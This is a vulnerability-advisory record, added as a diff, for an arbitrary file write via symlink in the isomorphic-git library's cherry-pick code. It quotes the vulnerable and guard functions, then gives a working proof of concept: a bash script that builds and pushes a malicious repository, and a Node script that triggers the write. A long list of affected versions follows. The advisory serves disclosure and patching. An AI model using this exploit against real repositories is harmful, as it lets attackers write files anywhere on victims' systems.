@@ -1,0 +1,605 @@
+advisory_id: GHSA-pvh8-4vwp-j58p
+datasource_id: github_osv/GHSA-pvh8-4vwp-j58p
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/11/GHSA-pvh8-4vwp-j58p/GHSA-pvh8-4vwp-j58p.json
+aliases:
+  - CVE-2026-86017
+summary: "isomorphic-git: Arbitrary File Write via Symlink\n### Summary\nThere is an **arbitrary\
+  \ file write vulnerability** in `isomorphic-git` (verified on `v1.38.7`). When applying tree\
+  \ changes during `git cherry-pick`, the helper `applyTreeChanges` materializes files by joining\
+  \ the worktree root with the entry path and writing the blob contents, but it never checks\
+  \ whether any leading path component is a symbolic link. An attacker who can cause a victim\
+  \ repository to contain a tracked symlink such as `link -> /` can later supply a cherry-pick\
+  \ tree containing `link/tmp/<file>`; `isomorphic-git` follows the symlink and writes the file\
+  \ outside the worktree. This vulnerability may lead to remote code execution, privilege escalation,\
+  \ data corruption, or denial of service.\n\n### Details\nThe vulnerable logic is in `applyTreeChanges`\
+  \ at `src/utils/walkerToTreeEntryMap.js:260-295`. For every changed blob it builds the on-disk\
+  \ path and writes it directly:\n\n```javascript\n// src/utils/walkerToTreeEntryMap.js:260-295\n\
+  // apply the changes to work dir\nawait acquireLock({ fs, gitdir, dirRemoved, ops }, async\
+  \ () => {\n  for (const op of ops) {\n    const currentFilepath = join(dir, op.filepath)\n\
+  \    switch (op.method) {\n      // ...\n      case 'write':\n        // only writes if file\
+  \ is not in the removedDirs\n        if (\n          !dirRemoved.some(removedDir =>\n    \
+  \        currentFilepath.startsWith(removedDir)\n          )\n        ) {\n          const\
+  \ { object } = await _readObject({\n            fs,\n            cache: {},\n            gitdir,\n\
+  \            oid: op.oid,\n          })\n          // just like checkout, since mode only\
+  \ applicable to create, not update, delete first\n          if (await fs.exists(currentFilepath))\
+  \ {\n            await fs.rm(currentFilepath)\n          }\n          await fs.write(currentFilepath,\
+  \ object) // only handles regular files for now\n        }\n        break\n    }\n  }\n})\n\
+  ```\n\n`join(dir, op.filepath)` produces a path such as `/victim/link/tmp/isomorphic-git-poc-01`.\
+  \ When `link` is a tracked symlink to `/`, the subsequent `fs.write(currentFilepath, object)`\
+  \ follows the symlink and writes `/tmp/isomorphic-git-poc-01`. No call is made to the leading-path\
+  \ symlink guard that the main checkout code uses.\n\nThe main checkout routine protects the\
+  \ exact same operation with `assertNoSymlinkInLeadingPath` (`src/commands/checkout.js:30-43`):\n\
+  \n```javascript\n// src/commands/checkout.js:30-43\nasync function assertNoSymlinkInLeadingPath(fs,\
+  \ dir, fullpath) {\n  const parts = fullpath.split('/')\n  parts.pop() // the final segment\
+  \ is the entry being written, not a leading dir\n  let current = dir\n  for (const part of\
+  \ parts) {\n    if (part === '' || part === '.') continue\n    current = `${current}/${part}`\n\
+  \    const stats = await fs.lstat(current)\n    // lstat returns null when the path doesn't\
+  \ exist yet (nothing to traverse).\n    if (stats && stats.isSymbolicLink()) {\n      throw\
+  \ new UnsafeFilepathError(fullpath)\n    }\n  }\n}\n```\n\nThat guard is invoked by the regular\
+  \ checkout path at `src/commands/checkout.js:251`, `:324` and `:731`, but it is **not** invoked\
+  \ by `applyTreeChanges`.\n\n\n### PoC\n1. Build/push the malicious repo:\n\n```sh\n#!/usr/bin/env\
+  \ bash\nset -euo pipefail\n\nREMOTE_URL='ssh://git@127.0.0.1:222/admin/test-repo.git'\nBRANCH='isomorphic-poc'\n\
+  TARGET_DIR='/'\nMARKER_NAME='isomorphic-git-poc-01'\nMARKER_CONTENT='pwned by isomorphic-git'\n\
+  BUILD_BASE='./isogit-poc'\nREPO_DIR=\"$BUILD_BASE/repo\"\n\nOIDS_FILE=\"$(cd \"$(dirname \"\
+  $0\")\" && pwd)/poc-oids.env\"\n\nexport GIT_SSH_COMMAND='ssh -p 222 -o BatchMode=yes -o StrictHostKeyChecking=no'\n\
+  \nlog() { echo \"[+] $*\" >&2; }\n\nreset_remote_branch() {\n  local path=\"$1\"\n  git init\
+  \ \"$path\" -q -b main\n  git -C \"$path\" commit --allow-empty -m reset -q\n  git -C \"$path\"\
+  \ push --force \"$REMOTE_URL\" \"main:$BRANCH\" >/dev/null 2>&1\n}\n\n# git_commit <repo>\
+  \ <tree_oid> [<parent_oid>] -> commit_oid\ngit_commit() {\n  local repo=\"$1\" tree=\"$2\"\
+  \ parent=\"${3:-}\"\n  local now tz author body_file oid\n  now=$(date +%s)\n  tz=$(date +%z)\n\
+  \  author=\"attacker <attacker@example.com> ${now} ${tz}\"\n  body_file=$(mktemp)\n  {\n \
+  \   echo \"tree $tree\"\n    [ -n \"$parent\" ] && echo \"parent $parent\"\n    echo \"author\
+  \ $author\"\n    echo \"committer $author\"\n    echo\n    echo \"poc\"\n  } > \"$body_file\"\
+  \n  oid=$(git -C \"$repo\" hash-object -w -t commit --stdin < \"$body_file\")\n  rm -f \"\
+  $body_file\"\n  echo -n \"$oid\"\n}\n\nmain() {\n  mkdir -p \"$BUILD_BASE\"\n  local tmp_reset\n\
+  \  tmp_reset=$(mktemp -d)\n  trap 'rm -rf \"${tmp_reset:-}\" \"$BUILD_BASE\"' EXIT\n\n  reset_remote_branch\
+  \ \"$tmp_reset\"\n  log \"reset remote branch $BRANCH\"\n\n  rm -rf \"$REPO_DIR\"\n  mkdir\
+  \ -p \"$REPO_DIR\"\n  git init \"$REPO_DIR\" -q -b main\n  ln -s \"$TARGET_DIR\" \"$REPO_DIR/link\"\
+  \n  git -C \"$REPO_DIR\" add link\n  git -C \"$REPO_DIR\" commit -q -m 'init symlink'\n  local\
+  \ head_oid\n  head_oid=$(git -C \"$REPO_DIR\" rev-parse HEAD)\n\n  # Build the malicious tree:\
+  \ link/tmp/<marker>.\n  local blob_oid file_tree_oid sub_tree_oid mal_tree_oid mal_commit_oid\n\
+  \  blob_oid=$(echo -n \"$MARKER_CONTENT\" | git -C \"$REPO_DIR\" hash-object -w --stdin)\n\
+  \  file_tree_oid=$(echo \"100644 blob $blob_oid\t$MARKER_NAME\" | git -C \"$REPO_DIR\" mktree)\n\
+  \  sub_tree_oid=$(echo \"040000 tree $file_tree_oid\ttmp\" | git -C \"$REPO_DIR\" mktree)\n\
+  \  mal_tree_oid=$(echo \"040000 tree $sub_tree_oid\tlink\" | git -C \"$REPO_DIR\" mktree)\n\
+  \n  mal_commit_oid=$(git_commit \"$REPO_DIR\" \"$mal_tree_oid\" \"$head_oid\")\n  git -C \"\
+  $REPO_DIR\" update-ref refs/heads/main \"$mal_commit_oid\"\n  git -C \"$REPO_DIR\" push --force\
+  \ \"$REMOTE_URL\" \"main:$BRANCH\" >/dev/null 2>&1\n  log \"pushed malicious commit $mal_commit_oid\"\
+  \n\n  cat > \"$OIDS_FILE\" <<EOF\nHEAD_OID=$head_oid\nMAL_COMMIT_OID=$mal_commit_oid\nEOF\n\
+  }\n\nmain \"$@\"\n```\n\n2. Trigger the vulnerability through the SDK from a fresh clone:\n\
+  \n```js\nconst fs = require('fs')\n// Install isomorphic-git v1.38.7 locally before running\
+  \ this PoC:\n//   npm install --no-save isomorphic-git@1.38.7\nconst { default: git } = require('isomorphic-git')\n\
+  \nconst REMOTE_URL = 'http://127.0.0.1:3000/admin/test-repo.git'\nconst BRANCH = 'isomorphic-poc'\n\
+  const VICTIM_DIR = './victim'\nconst OIDS_FILE = __dirname + '/poc-oids.env'\n\nfunction loadOids()\
+  \ {\n  if (!fs.existsSync(OIDS_FILE)) {\n    console.error(`[-] oids file not found: ${OIDS_FILE}\
+  \ (run ./build_repo.sh first)`)\n    process.exit(2)\n  }\n  const env = {}\n  for (const\
+  \ line of fs.readFileSync(OIDS_FILE, 'utf8').split('\\n')) {\n    const m = line.match(/^([A-Z_]+)=(.*)$/)\n\
+  \    if (m) env[m[1]] = m[2]\n  }\n  if (!env.HEAD_OID || !env.MAL_COMMIT_OID) {\n    console.error(`[-]\
+  \ oids file missing HEAD_OID or MAL_COMMIT_OID`)\n    process.exit(2)\n  }\n  return env\n\
+  }\n\nasync function main() {\n  const { HEAD_OID, MAL_COMMIT_OID } = loadOids()\n\n  fs.rmSync(VICTIM_DIR,\
+  \ { recursive: true, force: true })\n  fs.mkdirSync(VICTIM_DIR, { recursive: true })\n\n \
+  \ console.log(`[+] clone ${REMOTE_URL} -> ${VICTIM_DIR}`)\n  await git.clone({\n    fs,\n\
+  \    http: require('isomorphic-git/http/node'),\n    dir: VICTIM_DIR,\n    url: REMOTE_URL,\n\
+  \    ref: BRANCH,\n    singleBranch: true,\n    noCheckout: true,\n  })\n\n  console.log(`[+]\
+  \ checkout symlink commit ${HEAD_OID.slice(0, 8)}`)\n  await git.checkout({ fs, dir: VICTIM_DIR,\
+  \ ref: HEAD_OID })\n\n  console.log(`[+] cherryPick ${MAL_COMMIT_OID.slice(0, 8)}`)\n  await\
+  \ git.cherryPick({\n    fs,\n    dir: VICTIM_DIR,\n    oid: MAL_COMMIT_OID,\n    author: {\
+  \ name: 'poc', email: 'poc@example.com' },\n    committer: { name: 'poc', email: 'poc@example.com'\
+  \ },\n  })\n\n  console.log('[+] done')\n}\n\nmain().catch(err => { console.error(err); process.exit(1)\
+  \ })\n```\n\n3. Verify the arbitrary write:\n\n```sh\n$ cat /tmp/isomorphic-git-poc-01\n#\
+  \ pwned by isomorphic-git\n```\n### Impact\nThis leads to an arbitrary file write relative\
+  \ to the filesystem root (or anywhere the symlink points), enabling data tampering, code injection\
+  \ into interpreted files, and other follow-on impact depending on the target path."
+impacted_packages:
+  - purl: pkg:npm/isomorphic-git
+    affected_versions: vers:npm/<1.38.8
+    fixed_versions: vers:npm/1.38.8
+    affected_packages:
+      - pkg:npm/isomorphic-git@0.0.1
+      - pkg:npm/isomorphic-git@0.0.2
+      - pkg:npm/isomorphic-git@0.0.3
+      - pkg:npm/isomorphic-git@0.0.4
+      - pkg:npm/isomorphic-git@0.0.5
+      - pkg:npm/isomorphic-git@0.0.6
+      - pkg:npm/isomorphic-git@0.0.7
+      - pkg:npm/isomorphic-git@0.0.8
+      - pkg:npm/isomorphic-git@0.0.9
+      - pkg:npm/isomorphic-git@0.0.10
+      - pkg:npm/isomorphic-git@0.0.11
+      - pkg:npm/isomorphic-git@0.0.12
+      - pkg:npm/isomorphic-git@0.0.13
+      - pkg:npm/isomorphic-git@0.0.14
+      - pkg:npm/isomorphic-git@0.0.15
+      - pkg:npm/isomorphic-git@0.0.16
+      - pkg:npm/isomorphic-git@0.0.17
+      - pkg:npm/isomorphic-git@0.0.18
+      - pkg:npm/isomorphic-git@0.0.19
+      - pkg:npm/isomorphic-git@0.0.20
+      - pkg:npm/isomorphic-git@0.0.21
+      - pkg:npm/isomorphic-git@0.0.22
+      - pkg:npm/isomorphic-git@0.0.23
+      - pkg:npm/isomorphic-git@0.0.24
+      - pkg:npm/isomorphic-git@0.0.25
+      - pkg:npm/isomorphic-git@0.0.26
+      - pkg:npm/isomorphic-git@0.0.27
+      - pkg:npm/isomorphic-git@0.0.28
+      - pkg:npm/isomorphic-git@0.0.29
+      - pkg:npm/isomorphic-git@0.0.30
+      - pkg:npm/isomorphic-git@0.0.31
+      - pkg:npm/isomorphic-git@0.0.32
+      - pkg:npm/isomorphic-git@0.0.33
+      - pkg:npm/isomorphic-git@0.0.34
+      - pkg:npm/isomorphic-git@0.0.35
+      - pkg:npm/isomorphic-git@0.0.36
+      - pkg:npm/isomorphic-git@0.0.37
+      - pkg:npm/isomorphic-git@0.0.38
+      - pkg:npm/isomorphic-git@0.1.0
+      - pkg:npm/isomorphic-git@0.2.0
+      - pkg:npm/isomorphic-git@0.2.1
+      - pkg:npm/isomorphic-git@0.3.0
+      - pkg:npm/isomorphic-git@0.4.0
+      - pkg:npm/isomorphic-git@0.5.0
+      - pkg:npm/isomorphic-git@0.5.1
+      - pkg:npm/isomorphic-git@0.6.0
+      - pkg:npm/isomorphic-git@0.6.1
+      - pkg:npm/isomorphic-git@0.7.0
+      - pkg:npm/isomorphic-git@0.7.1
+      - pkg:npm/isomorphic-git@0.7.2
+      - pkg:npm/isomorphic-git@0.8.0
+      - pkg:npm/isomorphic-git@0.8.1
+      - pkg:npm/isomorphic-git@0.9.0
+      - pkg:npm/isomorphic-git@0.9.1
+      - pkg:npm/isomorphic-git@0.9.2
+      - pkg:npm/isomorphic-git@0.9.3
+      - pkg:npm/isomorphic-git@0.9.4
+      - pkg:npm/isomorphic-git@0.9.5
+      - pkg:npm/isomorphic-git@0.9.6
+      - pkg:npm/isomorphic-git@0.9.7
+      - pkg:npm/isomorphic-git@0.9.8
+      - pkg:npm/isomorphic-git@0.9.9
+      - pkg:npm/isomorphic-git@0.10.0
+      - pkg:npm/isomorphic-git@0.10.1
+      - pkg:npm/isomorphic-git@0.10.2
+      - pkg:npm/isomorphic-git@0.11.0
+      - pkg:npm/isomorphic-git@0.11.1
+      - pkg:npm/isomorphic-git@0.11.2
+      - pkg:npm/isomorphic-git@0.11.3
+      - pkg:npm/isomorphic-git@0.12.0
+      - pkg:npm/isomorphic-git@0.12.1
+      - pkg:npm/isomorphic-git@0.12.2
+      - pkg:npm/isomorphic-git@0.12.3
+      - pkg:npm/isomorphic-git@0.13.0
+      - pkg:npm/isomorphic-git@0.13.1
+      - pkg:npm/isomorphic-git@0.13.2
+      - pkg:npm/isomorphic-git@0.14.0
+      - pkg:npm/isomorphic-git@0.14.1
+      - pkg:npm/isomorphic-git@0.14.2
+      - pkg:npm/isomorphic-git@0.14.3
+      - pkg:npm/isomorphic-git@0.15.0
+      - pkg:npm/isomorphic-git@0.16.0
+      - pkg:npm/isomorphic-git@0.17.0
+      - pkg:npm/isomorphic-git@0.17.1
+      - pkg:npm/isomorphic-git@0.17.2
+      - pkg:npm/isomorphic-git@0.17.3
+      - pkg:npm/isomorphic-git@0.18.0
+      - pkg:npm/isomorphic-git@0.18.1
+      - pkg:npm/isomorphic-git@0.18.2
+      - pkg:npm/isomorphic-git@0.18.3
+      - pkg:npm/isomorphic-git@0.18.4
+      - pkg:npm/isomorphic-git@0.18.5
+      - pkg:npm/isomorphic-git@0.19.0
+      - pkg:npm/isomorphic-git@0.19.1
+      - pkg:npm/isomorphic-git@0.19.2
+      - pkg:npm/isomorphic-git@0.19.3
+      - pkg:npm/isomorphic-git@0.19.4
+      - pkg:npm/isomorphic-git@0.19.5
+      - pkg:npm/isomorphic-git@0.19.6
+      - pkg:npm/isomorphic-git@0.19.7
+      - pkg:npm/isomorphic-git@0.19.8
+      - pkg:npm/isomorphic-git@0.19.9
+      - pkg:npm/isomorphic-git@0.19.10
+      - pkg:npm/isomorphic-git@0.19.11
+      - pkg:npm/isomorphic-git@0.20.0
+      - pkg:npm/isomorphic-git@0.21.0
+      - pkg:npm/isomorphic-git@0.21.1
+      - pkg:npm/isomorphic-git@0.22.0
+      - pkg:npm/isomorphic-git@0.22.1
+      - pkg:npm/isomorphic-git@0.22.2
+      - pkg:npm/isomorphic-git@0.22.3
+      - pkg:npm/isomorphic-git@0.23.0
+      - pkg:npm/isomorphic-git@0.24.0
+      - pkg:npm/isomorphic-git@0.24.1
+      - pkg:npm/isomorphic-git@0.24.2
+      - pkg:npm/isomorphic-git@0.24.3
+      - pkg:npm/isomorphic-git@0.24.4
+      - pkg:npm/isomorphic-git@0.25.0
+      - pkg:npm/isomorphic-git@0.26.0
+      - pkg:npm/isomorphic-git@0.27.0
+      - pkg:npm/isomorphic-git@0.28.0
+      - pkg:npm/isomorphic-git@0.28.1
+      - pkg:npm/isomorphic-git@0.28.2
+      - pkg:npm/isomorphic-git@0.28.3
+      - pkg:npm/isomorphic-git@0.29.0
+      - pkg:npm/isomorphic-git@0.30.0
+      - pkg:npm/isomorphic-git@0.31.0
+      - pkg:npm/isomorphic-git@0.31.1
+      - pkg:npm/isomorphic-git@0.32.0
+      - pkg:npm/isomorphic-git@0.33.0
+      - pkg:npm/isomorphic-git@0.33.1
+      - pkg:npm/isomorphic-git@0.34.0
+      - pkg:npm/isomorphic-git@0.34.1
+      - pkg:npm/isomorphic-git@0.34.2
+      - pkg:npm/isomorphic-git@0.34.3
+      - pkg:npm/isomorphic-git@0.35.0
+      - pkg:npm/isomorphic-git@0.35.1
+      - pkg:npm/isomorphic-git@0.35.2
+      - pkg:npm/isomorphic-git@0.35.3
+      - pkg:npm/isomorphic-git@0.35.4
+      - pkg:npm/isomorphic-git@0.35.5
+      - pkg:npm/isomorphic-git@0.35.6
+      - pkg:npm/isomorphic-git@0.35.7
+      - pkg:npm/isomorphic-git@0.36.0
+      - pkg:npm/isomorphic-git@0.36.1
+      - pkg:npm/isomorphic-git@0.37.0
+      - pkg:npm/isomorphic-git@0.37.1
+      - pkg:npm/isomorphic-git@0.37.2
+      - pkg:npm/isomorphic-git@0.37.3
+      - pkg:npm/isomorphic-git@0.37.4
+      - pkg:npm/isomorphic-git@0.38.0
+      - pkg:npm/isomorphic-git@0.38.1
+      - pkg:npm/isomorphic-git@0.38.2
+      - pkg:npm/isomorphic-git@0.39.0
+      - pkg:npm/isomorphic-git@0.39.1
+      - pkg:npm/isomorphic-git@0.39.2
+      - pkg:npm/isomorphic-git@0.39.3
+      - pkg:npm/isomorphic-git@0.39.4
+      - pkg:npm/isomorphic-git@0.40.0
+      - pkg:npm/isomorphic-git@0.40.1
+      - pkg:npm/isomorphic-git@0.40.2
+      - pkg:npm/isomorphic-git@0.40.3
+      - pkg:npm/isomorphic-git@0.40.4
+      - pkg:npm/isomorphic-git@0.41.0
+      - pkg:npm/isomorphic-git@0.42.0
+      - pkg:npm/isomorphic-git@0.43.0
+      - pkg:npm/isomorphic-git@0.43.1
+      - pkg:npm/isomorphic-git@0.43.2
+      - pkg:npm/isomorphic-git@0.44.0
+      - pkg:npm/isomorphic-git@0.44.1
+      - pkg:npm/isomorphic-git@0.44.2
+      - pkg:npm/isomorphic-git@0.45.0
+      - pkg:npm/isomorphic-git@0.45.1
+      - pkg:npm/isomorphic-git@0.45.2
+      - pkg:npm/isomorphic-git@0.46.0
+      - pkg:npm/isomorphic-git@0.46.1
+      - pkg:npm/isomorphic-git@0.46.2
+      - pkg:npm/isomorphic-git@0.46.3
+      - pkg:npm/isomorphic-git@0.46.4
+      - pkg:npm/isomorphic-git@0.47.0
+      - pkg:npm/isomorphic-git@0.48.0
+      - pkg:npm/isomorphic-git@0.49.0
+      - pkg:npm/isomorphic-git@0.50.0
+      - pkg:npm/isomorphic-git@0.50.1
+      - pkg:npm/isomorphic-git@0.51.0
+      - pkg:npm/isomorphic-git@0.51.1
+      - pkg:npm/isomorphic-git@0.51.2
+      - pkg:npm/isomorphic-git@0.51.3
+      - pkg:npm/isomorphic-git@0.51.4
+      - pkg:npm/isomorphic-git@0.51.5
+      - pkg:npm/isomorphic-git@0.51.6
+      - pkg:npm/isomorphic-git@0.51.7
+      - pkg:npm/isomorphic-git@0.51.8
+      - pkg:npm/isomorphic-git@0.51.9
+      - pkg:npm/isomorphic-git@0.51.10
+      - pkg:npm/isomorphic-git@0.51.11
+      - pkg:npm/isomorphic-git@0.51.12
+      - pkg:npm/isomorphic-git@0.51.13
+      - pkg:npm/isomorphic-git@0.52.0
+      - pkg:npm/isomorphic-git@0.52.1
+      - pkg:npm/isomorphic-git@0.53.0
+      - pkg:npm/isomorphic-git@0.54.0
+      - pkg:npm/isomorphic-git@0.54.1
+      - pkg:npm/isomorphic-git@0.54.2
+      - pkg:npm/isomorphic-git@0.55.0
+      - pkg:npm/isomorphic-git@0.55.1
+      - pkg:npm/isomorphic-git@0.55.2
+      - pkg:npm/isomorphic-git@0.55.3
+      - pkg:npm/isomorphic-git@0.55.4
+      - pkg:npm/isomorphic-git@0.55.5
+      - pkg:npm/isomorphic-git@0.55.6
+      - pkg:npm/isomorphic-git@0.56.0
+      - pkg:npm/isomorphic-git@0.57.0
+      - pkg:npm/isomorphic-git@0.57.1
+      - pkg:npm/isomorphic-git@0.58.0
+      - pkg:npm/isomorphic-git@0.58.1
+      - pkg:npm/isomorphic-git@0.58.2
+      - pkg:npm/isomorphic-git@0.59.0
+      - pkg:npm/isomorphic-git@0.60.0
+      - pkg:npm/isomorphic-git@0.60.1
+      - pkg:npm/isomorphic-git@0.60.2
+      - pkg:npm/isomorphic-git@0.61.0
+      - pkg:npm/isomorphic-git@0.62.0
+      - pkg:npm/isomorphic-git@0.63.0
+      - pkg:npm/isomorphic-git@0.64.0
+      - pkg:npm/isomorphic-git@0.64.1
+      - pkg:npm/isomorphic-git@0.64.2
+      - pkg:npm/isomorphic-git@0.64.3
+      - pkg:npm/isomorphic-git@0.64.4
+      - pkg:npm/isomorphic-git@0.64.5
+      - pkg:npm/isomorphic-git@0.64.6
+      - pkg:npm/isomorphic-git@0.65.0
+      - pkg:npm/isomorphic-git@0.65.1
+      - pkg:npm/isomorphic-git@0.66.0
+      - pkg:npm/isomorphic-git@0.67.0
+      - pkg:npm/isomorphic-git@0.67.1
+      - pkg:npm/isomorphic-git@0.67.2
+      - pkg:npm/isomorphic-git@0.67.3
+      - pkg:npm/isomorphic-git@0.67.4
+      - pkg:npm/isomorphic-git@0.67.5
+      - pkg:npm/isomorphic-git@0.68.0
+      - pkg:npm/isomorphic-git@0.69.0
+      - pkg:npm/isomorphic-git@0.70.0
+      - pkg:npm/isomorphic-git@0.70.1
+      - pkg:npm/isomorphic-git@0.70.2
+      - pkg:npm/isomorphic-git@0.70.3
+      - pkg:npm/isomorphic-git@0.70.4
+      - pkg:npm/isomorphic-git@0.70.5
+      - pkg:npm/isomorphic-git@0.70.6
+      - pkg:npm/isomorphic-git@0.70.7
+      - pkg:npm/isomorphic-git@0.70.8
+      - pkg:npm/isomorphic-git@0.70.9
+      - pkg:npm/isomorphic-git@0.71.0
+      - pkg:npm/isomorphic-git@0.72.0
+      - pkg:npm/isomorphic-git@0.72.1
+      - pkg:npm/isomorphic-git@0.73.0
+      - pkg:npm/isomorphic-git@0.73.1
+      - pkg:npm/isomorphic-git@0.73.2
+      - pkg:npm/isomorphic-git@0.73.3
+      - pkg:npm/isomorphic-git@0.74.0
+      - pkg:npm/isomorphic-git@0.75.0
+      - pkg:npm/isomorphic-git@0.75.1
+      - pkg:npm/isomorphic-git@0.76.0
+      - pkg:npm/isomorphic-git@0.77.0
+      - pkg:npm/isomorphic-git@0.77.1
+      - pkg:npm/isomorphic-git@0.78.0
+      - pkg:npm/isomorphic-git@0.78.1
+      - pkg:npm/isomorphic-git@0.78.2
+      - pkg:npm/isomorphic-git@0.78.3
+      - pkg:npm/isomorphic-git@0.78.4
+      - pkg:npm/isomorphic-git@0.78.5
+      - pkg:npm/isomorphic-git@1.0.0-beta.1
+      - pkg:npm/isomorphic-git@1.0.0-beta.2
+      - pkg:npm/isomorphic-git@1.0.0-beta.3
+      - pkg:npm/isomorphic-git@1.0.0-beta.4
+      - pkg:npm/isomorphic-git@1.0.0-beta.5
+      - pkg:npm/isomorphic-git@1.0.0-beta.6
+      - pkg:npm/isomorphic-git@1.0.0-beta.7
+      - pkg:npm/isomorphic-git@1.0.0-beta.8
+      - pkg:npm/isomorphic-git@1.0.0-beta.9
+      - pkg:npm/isomorphic-git@1.0.0-beta.10
+      - pkg:npm/isomorphic-git@1.0.0-beta.11
+      - pkg:npm/isomorphic-git@1.0.0-beta.12
+      - pkg:npm/isomorphic-git@1.0.0-beta.13
+      - pkg:npm/isomorphic-git@1.0.0-beta.14
+      - pkg:npm/isomorphic-git@1.0.0-beta.15
+      - pkg:npm/isomorphic-git@1.0.0-beta.16
+      - pkg:npm/isomorphic-git@1.0.0-beta.17
+      - pkg:npm/isomorphic-git@1.0.0-beta.18
+      - pkg:npm/isomorphic-git@1.0.0-beta.19
+      - pkg:npm/isomorphic-git@1.0.0-beta.20
+      - pkg:npm/isomorphic-git@1.0.0-beta.21
+      - pkg:npm/isomorphic-git@1.0.0-beta.22
+      - pkg:npm/isomorphic-git@1.0.0-beta.23
+      - pkg:npm/isomorphic-git@1.0.0-beta.24
+      - pkg:npm/isomorphic-git@1.0.0-beta.25
+      - pkg:npm/isomorphic-git@1.0.0-beta.26
+      - pkg:npm/isomorphic-git@1.0.0-beta.27
+      - pkg:npm/isomorphic-git@1.0.0-beta.28
+      - pkg:npm/isomorphic-git@1.0.0-beta.29
+      - pkg:npm/isomorphic-git@1.0.0-beta.30
+      - pkg:npm/isomorphic-git@1.0.0-beta.31
+      - pkg:npm/isomorphic-git@1.0.0-beta.32
+      - pkg:npm/isomorphic-git@1.0.0-beta.33
+      - pkg:npm/isomorphic-git@1.0.0-beta.34
+      - pkg:npm/isomorphic-git@1.0.0-beta.35
+      - pkg:npm/isomorphic-git@1.0.0-beta.36
+      - pkg:npm/isomorphic-git@1.0.0
+      - pkg:npm/isomorphic-git@1.1.0
+      - pkg:npm/isomorphic-git@1.1.1
+      - pkg:npm/isomorphic-git@1.1.2
+      - pkg:npm/isomorphic-git@1.1.3
+      - pkg:npm/isomorphic-git@1.1.4
+      - pkg:npm/isomorphic-git@1.1.5
+      - pkg:npm/isomorphic-git@1.1.6
+      - pkg:npm/isomorphic-git@1.2.0
+      - pkg:npm/isomorphic-git@1.3.0
+      - pkg:npm/isomorphic-git@1.3.1
+      - pkg:npm/isomorphic-git@1.3.2
+      - pkg:npm/isomorphic-git@1.4.0
+      - pkg:npm/isomorphic-git@1.4.1
+      - pkg:npm/isomorphic-git@1.4.2
+      - pkg:npm/isomorphic-git@1.4.3
+      - pkg:npm/isomorphic-git@1.4.4
+      - pkg:npm/isomorphic-git@1.5.0
+      - pkg:npm/isomorphic-git@1.6.0
+      - pkg:npm/isomorphic-git@1.7.0
+      - pkg:npm/isomorphic-git@1.7.1
+      - pkg:npm/isomorphic-git@1.7.2
+      - pkg:npm/isomorphic-git@1.7.3
+      - pkg:npm/isomorphic-git@1.7.4
+      - pkg:npm/isomorphic-git@1.7.5
+      - pkg:npm/isomorphic-git@1.7.6
+      - pkg:npm/isomorphic-git@1.7.7
+      - pkg:npm/isomorphic-git@1.7.8
+      - pkg:npm/isomorphic-git@1.8.0
+      - pkg:npm/isomorphic-git@1.8.1
+      - pkg:npm/isomorphic-git@1.8.2
+      - pkg:npm/isomorphic-git@1.8.3
+      - pkg:npm/isomorphic-git@1.8.4
+      - pkg:npm/isomorphic-git@1.8.5
+      - pkg:npm/isomorphic-git@1.8.6
+      - pkg:npm/isomorphic-git@1.8.7
+      - pkg:npm/isomorphic-git@1.8.8
+      - pkg:npm/isomorphic-git@1.8.9
+      - pkg:npm/isomorphic-git@1.8.10
+      - pkg:npm/isomorphic-git@1.9.0
+      - pkg:npm/isomorphic-git@1.9.1
+      - pkg:npm/isomorphic-git@1.9.2
+      - pkg:npm/isomorphic-git@1.10.0
+      - pkg:npm/isomorphic-git@1.10.1
+      - pkg:npm/isomorphic-git@1.10.2
+      - pkg:npm/isomorphic-git@1.10.3
+      - pkg:npm/isomorphic-git@1.10.4
+      - pkg:npm/isomorphic-git@1.10.5
+      - pkg:npm/isomorphic-git@1.11.0
+      - pkg:npm/isomorphic-git@1.11.1
+      - pkg:npm/isomorphic-git@1.11.2
+      - pkg:npm/isomorphic-git@1.12.0
+      - pkg:npm/isomorphic-git@1.12.1
+      - pkg:npm/isomorphic-git@1.13.0
+      - pkg:npm/isomorphic-git@1.13.1
+      - pkg:npm/isomorphic-git@1.14.0
+      - pkg:npm/isomorphic-git@1.15.0
+      - pkg:npm/isomorphic-git@1.15.1
+      - pkg:npm/isomorphic-git@1.15.2
+      - pkg:npm/isomorphic-git@1.16.0
+      - pkg:npm/isomorphic-git@1.17.0
+      - pkg:npm/isomorphic-git@1.17.1
+      - pkg:npm/isomorphic-git@1.17.2
+      - pkg:npm/isomorphic-git@1.17.3
+      - pkg:npm/isomorphic-git@1.18.0
+      - pkg:npm/isomorphic-git@1.18.1
+      - pkg:npm/isomorphic-git@1.18.2
+      - pkg:npm/isomorphic-git@1.18.3
+      - pkg:npm/isomorphic-git@1.19.0
+      - pkg:npm/isomorphic-git@1.19.1
+      - pkg:npm/isomorphic-git@1.19.2
+      - pkg:npm/isomorphic-git@1.19.3
+      - pkg:npm/isomorphic-git@1.20.0
+      - pkg:npm/isomorphic-git@1.21.0
+      - pkg:npm/isomorphic-git@1.22.0
+      - pkg:npm/isomorphic-git@1.23.0
+      - pkg:npm/isomorphic-git@1.24.0
+      - pkg:npm/isomorphic-git@1.24.1
+      - pkg:npm/isomorphic-git@1.24.2
+      - pkg:npm/isomorphic-git@1.24.3
+      - pkg:npm/isomorphic-git@1.24.4
+      - pkg:npm/isomorphic-git@1.24.5
+      - pkg:npm/isomorphic-git@1.25.0
+      - pkg:npm/isomorphic-git@1.25.1
+      - pkg:npm/isomorphic-git@1.25.2
+      - pkg:npm/isomorphic-git@1.25.3
+      - pkg:npm/isomorphic-git@1.25.4
+      - pkg:npm/isomorphic-git@1.25.5
+      - pkg:npm/isomorphic-git@1.25.6
+      - pkg:npm/isomorphic-git@1.25.7
+      - pkg:npm/isomorphic-git@1.25.8
+      - pkg:npm/isomorphic-git@1.25.9
+      - pkg:npm/isomorphic-git@1.25.10
+      - pkg:npm/isomorphic-git@1.26.0
+      - pkg:npm/isomorphic-git@1.26.1
+      - pkg:npm/isomorphic-git@1.26.2
+      - pkg:npm/isomorphic-git@1.26.3
+      - pkg:npm/isomorphic-git@1.26.4
+      - pkg:npm/isomorphic-git@1.26.5
+      - pkg:npm/isomorphic-git@1.27.0
+      - pkg:npm/isomorphic-git@1.27.1
+      - pkg:npm/isomorphic-git@1.27.2
+      - pkg:npm/isomorphic-git@1.27.3
+      - pkg:npm/isomorphic-git@1.28.0
+      - pkg:npm/isomorphic-git@1.29.0
+      - pkg:npm/isomorphic-git@1.30.0
+      - pkg:npm/isomorphic-git@1.30.1
